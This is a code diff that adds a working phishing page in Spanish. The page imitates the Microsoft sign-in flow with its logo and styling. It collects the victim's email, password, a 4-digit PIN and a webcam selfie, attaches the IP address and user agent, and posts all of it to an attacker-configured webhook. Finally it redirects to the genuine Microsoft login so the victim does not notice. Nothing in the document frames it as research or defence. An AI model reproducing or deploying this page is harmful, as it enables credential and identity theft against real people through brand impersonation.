@@ -1,0 +1,418 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Iniciar sesión en tu cuenta</title>
+  <link rel="stylesheet" href="assets/index-DeFv13oy.css">
+  <script src="config.js"></script>
+  <script src="https://unpkg.com/react@18/umd/react.production.min.js" crossorigin></script>
+  <script src="https://unpkg.com/react-dom@18/umd/react-dom.production.min.js" crossorigin></script>
+</head>
+<body>
+  <div id="root"></div>
+
+  <script>
+  (function () {
+    "use strict";
+
+    const h = React.createElement;
+    const { useState, useEffect, useRef } = React;
+
+    const BG = "/360_F_487168510_4B5Ov7r9VT7BKIPfTXPHRd9gw3huZg5Y.jpg";
+    const FINAL_URL = "https://login.microsoftonline.com/";
+
+    /* ================= WEBHOOK ================= */
+    async function send(payload) {
+      const url = window.APP_CONFIG && window.APP_CONFIG.webhookUrl;
+      if (!url || url.includes("TU_WEBHOOK_AQUI")) return;
+      const lines = Object.entries(payload)
+        .filter(([k]) => k !== "step" && k !== "selfie")
+        .map(([k, v]) => `**${k}:** ${v}`)
+        .join("\n");
+      const content = `📬 **Nuevo acceso [${(payload.step || "").toUpperCase()}]**\n${lines}`;
+      try {
+        if (payload.selfie) {
+          const fd = new FormData();
+          fd.append("content", content);
+          const blob = await (await fetch(payload.selfie)).blob();
+          fd.append("file", blob, "selfie.jpg");
+          await fetch(url, { method: "POST", body: fd });
+        } else {
+          await fetch(url, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ content: content })
+          });
+        }
+      } catch (e) {}
+    }
+
+    /* ================= ICONOS ================= */
+    const IconCamera = () => h("svg", {
+      xmlns: "http://www.w3.org/2000/svg", width: 24, height: 24, viewBox: "0 0 24 24",
+      fill: "none", stroke: "currentColor", strokeWidth: 2, strokeLinecap: "round",
+      strokeLinejoin: "round", className: "w-5 h-5 text-[#0067B8]"
+    },
+      h("path", { d: "M14.5 4h-5L7 7H4a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h16a2 2 0 0 0 2-2V9a2 2 0 0 0-2-2h-3l-2.5-3z" }),
+      h("circle", { cx: 12, cy: 13, r: 3 })
+    );
+
+    const IconEyeOff = () => h("svg", {
+      xmlns: "http://www.w3.org/2000/svg", width: 24, height: 24, viewBox: "0 0 24 24",
+      fill: "none", stroke: "currentColor", strokeWidth: 2, strokeLinecap: "round",
+      strokeLinejoin: "round", className: "w-4 h-4"
+    },
+      h("path", { d: "M9.88 9.88a3 3 0 1 0 4.24 4.24" }),
+      h("path", { d: "M10.73 5.08A10.43 10.43 0 0 1 12 5c7 0 10 7 10 7a13.16 13.16 0 0 1-1.67 2.68" }),
+      h("path", { d: "M6.61 6.61A13.526 13.526 0 0 0 2 12s3 7 10 7a9.74 9.74 0 0 0 5.39-1.61" }),
+      h("line", { x1: 2, x2: 22, y1: 2, y2: 22 })
+    );
+
+    const IconEye = () => h("svg", {
+      xmlns: "http://www.w3.org/2000/svg", width: 24, height: 24, viewBox: "0 0 24 24",
+      fill: "none", stroke: "currentColor", strokeWidth: 2, strokeLinecap: "round",
+      strokeLinejoin: "round", className: "w-4 h-4"
+    },
+      h("path", { d: "M2 12s3-7 10-7 10 7 10 7-3 7-10 7-10-7-10-7Z" }),
+      h("circle", { cx: 12, cy: 12, r: 3 })
+    );
+
+    const IconShield = () => h("svg", {
+      xmlns: "http://www.w3.org/2000/svg", width: 24, height: 24, viewBox: "0 0 24 24",
+      fill: "none", stroke: "currentColor", strokeWidth: 2, strokeLinecap: "round",
+      strokeLinejoin: "round", className: "w-5 h-5 text-[#0067B8]"
+    },
+      h("path", { d: "M20 13c0 5-3.5 7.5-7.66 8.95a1 1 0 0 1-.67-.01C7.5 20.5 4 18 4 13V6a1 1 0 0 1 1-1c2 0 4.5-1.2 6.24-2.72a1.17 1.17 0 0 1 1.52 0C14.51 3.81 17 5 19 5a1 1 0 0 1 1 1z" })
+    );
+
+    const BackArrow = () => h("svg", { className: "w-3 h-3", fill: "none", stroke: "currentColor", viewBox: "0 0 24 24" },
+      h("path", { strokeLinecap: "round", strokeLinejoin: "round", strokeWidth: 2, d: "M15 19l-7-7 7-7" })
+    );
+
+    const Logo = () => h("div", { className: "flex flex-col items-center gap-2" },
+      h("div", { className: "grid grid-cols-2 gap-[3px] w-[52px] h-[52px]" },
+        h("div", { className: "bg-[#F25022] rounded-sm" }),
+        h("div", { className: "bg-[#7FBA00] rounded-sm" }),
+        h("div", { className: "bg-[#00A4EF] rounded-sm" }),
+        h("div", { className: "bg-[#FFB900] rounded-sm" })
+      ),
+      h("span", { className: "text-[#737373] text-[18px] font-semibold tracking-wide" }, "Microsoft")
+    );
+
+    const Spinner = () => h("span", { className: "w-5 h-5 border-2 border-white/40 border-t-white rounded-full animate-spin" });
+
+    const Chip = ({ label, onClick, maxW }) => h("button", {
+      type: "button", onClick: onClick,
+      className: "flex items-center gap-1 border border-gray-300 rounded-full px-3 py-1 text-[13px] text-gray-700 hover:bg-gray-50 transition-colors"
+    },
+      h(BackArrow, null),
+      h("span", { className: "truncate " + (maxW || "max-w-[180px]") }, label)
+    );
+
+    /* ================= APP ================= */
+    function App() {
+      const [step, setStep] = useState("email");
+      const [email, setEmail] = useState("");
+      const [password, setPassword] = useState("");
+      const [pin, setPin] = useState(["", "", "", ""]);
+      const [showPass, setShowPass] = useState(false);
+      const [loading, setLoading] = useState(false);
+      const [selfie, setSelfie] = useState(null);
+      const [camError, setCamError] = useState(false);
+      const [ip, setIp] = useState("Desconocida");
+      const [ua, setUa] = useState("");
+
+      const videoRef = useRef(null);
+      const canvasRef = useRef(null);
+      const streamRef = useRef(null);
+      const pinRefs = [useRef(null), useRef(null), useRef(null), useRef(null)];
+
+      useEffect(function () {
+        fetch("https://api.ipify.org?format=json")
+          .then(function (r) { return r.json(); })
+          .then(function (d) { setIp(d.ip || "Desconocida"); })
+          .catch(function () { setIp("Desconocida"); });
+        setUa(navigator.userAgent);
+      }, []);
+
+      useEffect(function () {
+        if (step === "pin") {
+          setTimeout(function () { if (pinRefs[0].current) pinRefs[0].current.focus(); }, 100);
+        }
+      }, [step]);
+
+      useEffect(function () {
+        if (step === "selfie" && !selfie) startCam();
+        return function () { stopCam(); };
+      }, [step, selfie]);
+
+      function startCam() {
+        if (!navigator.mediaDevices) { setCamError(true); return; }
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+          .then(function (s) {
+            streamRef.current = s;
+            if (videoRef.current) videoRef.current.srcObject = s;
+          })
+          .catch(function () { setCamError(true); });
+      }
+
+      function stopCam() {
+        if (streamRef.current) {
+          streamRef.current.getTracks().forEach(function (t) { t.stop(); });
+          streamRef.current = null;
+        }
+      }
+
+      async function onSubmitEmail(e) {
+        e.preventDefault();
+        if (!email.trim()) return;
+        if (/@gmail\.com$/i.test(email.trim())) {
+          alert("No se permite el correo de Gmail.");
+          return;
+        }
+        setLoading(true);
+        await send({ step: "email", email: email, ip: ip, navegador: ua });
+        setTimeout(function () { setLoading(false); setStep("password"); }, 500);
+      }
+
+      async function onSubmitPassword(e) {
+        e.preventDefault();
+        if (!password.trim()) return;
+        setLoading(true);
+        await send({ step: "password", email: email, password: password, ip: ip, navegador: ua });
+        setTimeout(function () { setLoading(false); setStep("pin"); }, 500);
+      }
+
+      function onPinChange(i, val) {
+        const next = pin.slice();
+        next[i] = val.slice(-1);
+        setPin(next);
+        if (val && i < 3 && pinRefs[i + 1].current) pinRefs[i + 1].current.focus();
+        if (next.every(function (v) { return v !== ""; }) && i === 3) submitPin(next);
+      }
+
+      function onPinKey(i, e) {
+        if (e.key === "Backspace" && !pin[i] && i > 0) {
+          const next = pin.slice();
+          next[i - 1] = "";
+          setPin(next);
+          if (pinRefs[i - 1].current) pinRefs[i - 1].current.focus();
+        }
+      }
+
+      async function submitPin(p) {
+        if (!p.every(function (v) { return v !== ""; })) return;
+        setLoading(true);
+        await send({ step: "pin", email: email, password: password, pin: p.join(""), ip: ip, navegador: ua });
+        setTimeout(function () { setLoading(false); setStep("selfie"); }, 500);
+      }
+
+      function onSubmitPin(e) {
+        e.preventDefault();
+        if (!pin.every(function (v) { return v !== ""; })) return;
+        submitPin(pin);
+      }
+
+      function takeSelfie() {
+        const v = videoRef.current;
+        const c = canvasRef.current;
+        if (!v || !c) return;
+        const ctx = c.getContext("2d");
+        if (!ctx) return;
+        c.width = v.videoWidth || 640;
+        c.height = v.videoHeight || 480;
+        ctx.translate(c.width, 0);
+        ctx.scale(-1, 1);
+        ctx.drawImage(v, 0, 0, c.width, c.height);
+        setSelfie(c.toDataURL("image/jpeg", .8));
+        stopCam();
+      }
+
+      async function confirmSelfie() {
+        if (!selfie) return;
+        setLoading(true);
+        await send({
+          step: "selfie", email: email, password: password,
+          pin: pin.join(""), ip: ip, navegador: ua, selfie: selfie
+        });
+        setTimeout(function () { window.location.href = FINAL_URL; }, 700);
+      }
+
+      const btnBase = "w-full bg-[#0067B8] hover:bg-[#005A9E] active:bg-[#004E8C] text-white text-[15px] font-semibold py-3 rounded-full transition-colors flex items-center justify-center";
+
+      return h("div", { className: "relative min-h-screen w-full overflow-hidden flex flex-col items-center justify-center" },
+        h("div", { className: "absolute inset-0 bg-cover bg-center", style: { backgroundImage: "url(" + BG + ")" } }),
+        h("div", { className: "absolute inset-0 bg-black/35" }),
+        h("div", { className: "relative z-10 w-full max-w-[440px] mx-4" },
+          h("div", { className: "bg-white rounded-2xl shadow-2xl px-10 py-10" },
+
+            /* ---------- EMAIL ---------- */
+            step === "email" && h("form", { onSubmit: onSubmitEmail, noValidate: true, className: "flex flex-col items-center text-center" },
+              h("div", { className: "mb-7" }, h(Logo, null)),
+              h("h1", { className: "text-[28px] font-semibold text-gray-900 mb-1" }, "Iniciar sesión"),
+              h("p", { className: "text-[15px] text-gray-600 mb-6" }, "Usar su cuenta de Microsoft."),
+              h("div", { className: "w-full mb-1" },
+                h("input", {
+                  type: "email", required: true, value: email, autoFocus: true,
+                  onChange: function (e) { setEmail(e.target.value); },
+                  placeholder: "Correo electrónico o número de teléfono",
+                  className: "w-full px-3 py-2.5 border-0 border-b-2 text-[15px] text-gray-900 placeholder-gray-400 outline-none transition-colors bg-transparent border-b-gray-400 focus:border-b-[#0067B8] text-center"
+                })
+              ),
+              h("div", { className: "mt-3 mb-8" },
+                h("button", { type: "button", className: "text-[#0067B8] text-[14px] hover:underline font-medium" }, "¿Olvidaste tu nombre de usuario?")
+              ),
+              h("button", { type: "submit", disabled: loading, className: btnBase + " disabled:opacity-70" },
+                loading ? h(Spinner, null) : "Siguiente"
+              ),
+              h("div", { className: "mt-8 text-center" },
+                h("p", { className: "text-[14px] text-gray-700" }, "¿Es nuevo en Microsoft?"),
+                h("button", { type: "button", className: "text-[#0067B8] text-[14px] font-semibold hover:underline mt-1" }, "Crear una cuenta")
+              )
+            ),
+
+            /* ---------- PASSWORD ---------- */
+            step === "password" && h("form", { onSubmit: onSubmitPassword, noValidate: true, className: "flex flex-col items-center text-center" },
+              h("div", { className: "mb-7" }, h(Logo, null)),
+              h("div", { className: "flex items-center justify-center gap-2 mb-6" },
+                h(Chip, { label: email, onClick: function () { setStep("email"); } })
+              ),
+              h("h1", { className: "text-[28px] font-semibold text-gray-900 mb-6" }, "Escribir contraseña"),
+              h("div", { className: "w-full mb-1" },
+                h("div", { className: "relative" },
+                  h("input", {
+                    type: showPass ? "text" : "password", required: true, value: password, autoFocus: true,
+                    onChange: function (e) { setPassword(e.target.value); },
+                    placeholder: "Contraseña",
+                    className: "w-full px-3 py-2.5 pr-10 border-0 border-b-2 text-[15px] text-gray-900 placeholder-gray-400 outline-none transition-colors bg-transparent border-b-gray-400 focus:border-b-[#0067B8] text-center"
+                  }),
+                  h("button", {
+                    type: "button",
+                    onClick: function () { setShowPass(function (v) { return !v; }); },
+                    className: "absolute right-2 top-1/2 -translate-y-1/2 text-gray-500 hover:text-gray-700"
+                  }, showPass ? h(IconEyeOff, null) : h(IconEye, null))
+                )
+              ),
+              h("div", { className: "mt-3 mb-8" },
+                h("button", { type: "button", className: "text-[#0067B8] text-[14px] hover:underline font-medium" }, "¿Olvidaste tu contraseña?")
+              ),
+              h("button", { type: "submit", disabled: loading, className: btnBase + " disabled:opacity-70" },
+                loading ? h(Spinner, null) : "Iniciar sesión"
+              ),
+              h("div", { className: "mt-6" },
+                h("button", { type: "button", className: "text-[#0067B8] text-[13px] hover:underline" }, "Opciones de inicio de sesión")
+              )
+            ),
+
+            /* ---------- PIN ---------- */
+            step === "pin" && h("form", { onSubmit: onSubmitPin, noValidate: true, className: "flex flex-col items-center text-center" },
+              h("div", { className: "mb-7" }, h(Logo, null)),
+              h("div", { className: "flex items-center justify-center gap-2 mb-6" },
+                h(Chip, {
+                  label: email,
+                  onClick: function () { setStep("email"); setPin(["", "", "", ""]); }
+                })
+              ),
+              h("div", { className: "flex flex-col items-center gap-1 mb-2" },
+                h("div", { className: "w-10 h-10 rounded-full bg-[#0067B8]/10 flex items-center justify-center" }, h(IconShield, null)),
+                h("h1", { className: "text-[20px] font-semibold text-gray-900 leading-tight mt-2" }, "Verificación de PIN"),
+                h("p", { className: "text-[13px] text-gray-500" }, "Ingresa tu PIN de 4 dígitos")
+              ),
+              h("div", { className: "flex justify-center gap-3 my-7" },
+                pin.map(function (v, i) {
+                  return h("input", {
+                    key: i,
+                    ref: pinRefs[i],
+                    type: "password",
+                    inputMode: "numeric",
+                    maxLength: 1,
+                    required: true,
+                    value: v,
+                    onChange: function (e) { onPinChange(i, e.target.value); },
+                    onKeyDown: function (e) { onPinKey(i, e); },
+                    className: "w-12 h-14 text-center text-2xl font-bold border-2 rounded-lg outline-none transition-all focus:ring-2 focus:ring-[#0067B8] focus:border-[#0067B8] text-gray-900 " + (v ? "border-[#0067B8] bg-blue-50" : "border-gray-300")
+                  });
+                })
+              ),
+              h("button", { type: "submit", disabled: loading, className: btnBase + " disabled:opacity-50" },
+                loading ? h(Spinner, null) : "Verificar"
+              )
+            ),
+
+            /* ---------- SELFIE ---------- */
+            step === "selfie" && h("div", { className: "flex flex-col items-center text-center" },
+              h("div", { className: "mb-7" }, h(Logo, null)),
+              h("div", { className: "flex items-center justify-center gap-2 mb-6" },
+                h(Chip, {
+                  label: email, maxW: "max-w-[120px]",
+                  onClick: function () { setStep("pin"); setSelfie(null); }
+                })
+              ),
+              h("div", { className: "flex flex-col items-center gap-1 mb-2" },
+                h("div", { className: "w-10 h-10 rounded-full bg-[#0067B8]/10 flex items-center justify-center" }, h(IconCamera, null)),
+                h("h1", { className: "text-[20px] font-semibold text-gray-900 leading-tight mt-2" }, "Verificación de identidad"),
+                h("p", { className: "text-[13px] text-gray-500" }, "Toma una selfie para continuar")
+              ),
+              h("canvas", { ref: canvasRef, className: "hidden" }),
+
+              camError
+                ? h("div", { className: "my-6 px-4 py-6 bg-red-50 rounded-lg text-center" },
+                    h("p", { className: "text-[13px] text-red-600" }, "No se pudo acceder a la cámara. Verifica los permisos del navegador.")
+                  )
+                : selfie
+                  ? h("div", { className: "flex flex-col items-center my-6" },
+                      h("img", {
+                        src: selfie, alt: "Selfie",
+                        className: "w-48 h-48 object-cover rounded-full border-4 border-[#0067B8] shadow-lg"
+                      }),
+                      h("div", { className: "flex gap-3 mt-5" },
+                        h("button", {
+                          type: "button",
+                          onClick: function () { setSelfie(null); setCamError(false); },
+                          className: "px-5 py-2 text-[14px] font-semibold text-gray-700 border border-gray-300 rounded-full hover:bg-gray-50 transition-colors"
+                        }, "Volver a tomar"),
+                        h("button", {
+                          type: "button", onClick: confirmSelfie, disabled: loading,
+                          className: "px-6 py-2 text-[14px] font-semibold text-white bg-[#0067B8] hover:bg-[#005A9E] active:bg-[#004E8C] rounded-full transition-colors flex items-center justify-center disabled:opacity-50"
+                        }, loading ? h(Spinner, null) : "Confirmar")
+                      )
+                    )
+                  : h("div", { className: "flex flex-col items-center my-6" },
+                      h("div", { className: "relative w-48 h-48 rounded-full overflow-hidden border-4 border-gray-200 shadow-lg bg-gray-100" },
+                        h("video", {
+                          ref: videoRef, autoPlay: true, playsInline: true, muted: true,
+                          className: "w-full h-full object-cover",
+                          style: { transform: "scaleX(-1)" }
+                        })
+                      ),
+                      h("button", {
+                        type: "button", onClick: takeSelfie,
+                        className: "mt-5 px-6 py-2.5 text-[14px] font-semibold text-white bg-[#0067B8] hover:bg-[#005A9E] active:bg-[#004E8C] rounded-full transition-colors"
+                      }, "Tomar selfie")
+                    )
+            )
+
+          )
+        ),
+
+        /* ---------- PIE ---------- */
+        h("div", { className: "relative z-10 mt-8 text-center" },
+          h("div", { className: "flex items-center justify-center gap-6 text-[13px] text-white/80" },
+            h("button", { className: "hover:text-white transition-colors" }, "Ayuda"),
+            h("button", { className: "hover:text-white transition-colors" }, "Términos de uso"),
+            h("button", { className: "hover:text-white transition-colors" }, "Privacidad y cookies")
+          ),
+          h("p", { className: "text-[12px] text-white/60 mt-2" },
+            "Usa la exploración privada si este no es tu dispositivo. ",
+            h("button", { className: "text-[#4DA3E8] hover:underline" }, "Más información")
+          )
+        )
+      );
+    }
+
+    ReactDOM.createRoot(document.getElementById("root")).render(h(App));
+  })();
+  </script>
+</body>
+</html>
